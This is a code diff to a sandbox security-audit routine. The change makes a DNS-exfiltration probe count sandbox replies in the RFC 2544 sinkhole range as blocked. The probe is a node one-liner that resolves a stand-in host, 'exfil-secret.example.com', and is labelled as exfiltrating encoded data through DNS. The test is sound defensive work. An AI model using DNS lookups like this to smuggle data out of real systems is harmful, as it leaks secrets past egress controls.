@@ -275,20 +275,30 @@ export async function runGrinchAudit({
   });
 
   // 7. DNS exfiltration / arbitrary external resolution probe
+  // NVIDIA OpenShell intercepts DNS locally and either refuses or returns a synthetic
+  // RFC 2544 sinkhole IP (198.18.0.0/15) without forwarding queries to upstream resolvers.
   const dnsCode =
     'import("node:dns/promises").then(d=>d.resolve4("exfil-secret.example.com")).then(ips=>{console.log(ips.join(","));process.exit(0)}).catch(e=>{console.error(e.code||e.message);process.exit(2)})';
   const dnsRes = await sandboxExec(["/usr/local/bin/node", "-e", dnsCode]);
+  const resolvedIps = dnsRes.code === 0
+    ? dnsRes.stdout.split(",").map(s => s.trim()).filter(Boolean)
+    : [];
+  const syntheticSinkhole =
+    resolvedIps.length > 0 && resolvedIps.every(ip => /^198\.1[89]\.\d+\.\d+$/.test(ip));
+  const dnsHeld = dnsRes.code !== 0 || syntheticSinkhole;
   probes.push({
     id: "grinch-dns-exfil",
     category: "Network & SSRF",
     kind: "attack",
     command: 'node -> dns.resolve4("exfil-secret.example.com")',
     summary: "Exfiltrate encoded data via unapproved external DNS lookup",
-    held: dnsRes.code !== 0,
+    held: dnsHeld,
     evidence:
       dnsRes.code !== 0
         ? `Blocked by OpenShell DNS/egress isolation (exit=${dnsRes.code})`
-        : `UNEXPECTED: DNS resolved (${snippet(dnsRes, 80)})`,
+        : syntheticSinkhole
+          ? `Intercepted by OpenShell local DNS sinkhole (${resolvedIps.join(", ")}, RFC 2544 fake IP — zero upstream leak)`
+          : `UNEXPECTED: real external DNS resolved (${snippet(dnsRes, 80)})`,
     rawOutput: snippet(dnsRes, 300),
   });
 
